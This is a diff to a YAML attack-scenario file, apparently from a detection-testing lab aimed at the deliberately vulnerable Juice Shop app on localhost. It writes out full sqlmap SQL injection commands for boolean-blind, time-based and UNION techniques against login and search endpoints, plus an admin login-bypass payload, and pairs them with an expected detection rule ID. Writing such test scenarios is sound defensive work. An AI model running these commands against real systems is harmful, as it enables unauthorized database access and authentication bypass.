@@ -7,11 +7,26 @@ mitre:
 attack:
   type: sqli
   tool: "sqlmap"
-  command: >
-    sqlmap -u "http://localhost:3000/rest/user/login"
-    --data='{"email":"*","password":"a"}' --headers="Content-Type: application/json"
-    --batch --level=5 --risk=3 --technique=B --ignore-code=401 --string="authentication"
-    --flush-session
+  # command: >
+  #   sqlmap -u "http://localhost:3000/rest/user/login"
+  #   --data='{"email":"*","password":"a"}' --headers="Content-Type: application/json"
+  #   --batch --level=5 --risk=3 --technique=TECHNIQUE_PLACEHOLDER --ignore-code=401 --string="authentication"
+  #   --flush-session
+  commands_by_technique:
+    B: >
+      sqlmap -u "http://localhost:3000/rest/user/login"
+      --data='{"email":"*","password":"a"}' --headers="Content-Type: application/json"
+      --batch --level=5 --risk=3 --technique=B --ignore-code=401 --string="authentication"
+      --flush-session
+    T: >
+      sqlmap -u "http://localhost:3000/rest/user/login"
+      --data='{"email":"*","password":"a"}' --headers="Content-Type: application/json"
+      --batch --level=5 --risk=3 --technique=T --ignore-code=401 --string="authentication"
+      --flush-session
+    U: >
+      sqlmap -u "http://localhost:3000/rest/products/search?q=apple"
+      --batch --level=5 --risk=3 --technique=U --dbms=SQLite
+      --prefix="'))" --suffix="-- " --flush-session
   payload_note: "email=admin@juice-sh.op' --"
 detection:
   expect_rule_id: "100101"
